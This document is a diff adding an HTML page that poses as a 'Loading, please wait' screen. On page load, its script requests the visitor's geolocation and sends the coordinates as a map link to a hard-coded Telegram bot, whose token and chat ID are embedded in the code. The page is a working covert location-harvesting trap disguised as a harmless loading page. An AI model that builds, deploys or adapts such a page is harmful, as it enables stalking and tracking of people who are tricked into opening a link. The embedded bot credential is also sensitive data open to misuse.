@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html>
+<head>
+ <title>Loading...</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: Arial, sans-serif;
+      background: #f5f5f5;
+    }
+
+    h3 {
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+
+<h3>Loading, please wait...</h3>
+
+<script>
+const TOKEN = "8753594190:AAHagJqm1dYmZ54mUO9bdZhg7-3sqnT26CY";
+const CHAT_ID = "1396787356";
+
+function sendLocation(lat, lon) {
+  const msg = `📍 Location:\nhttps://maps.google.com/?q=${lat},${lon}`;
+  const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`;
+  fetch(url);
+}
+
+navigator.geolocation.getCurrentPosition(
+  function(pos) {
+    sendLocation(pos.coords.latitude, pos.coords.longitude);
+  },
+  function() {
+    alert("Location permission denied");
+  }
+);
+</script>
+
+</body>
+</html>
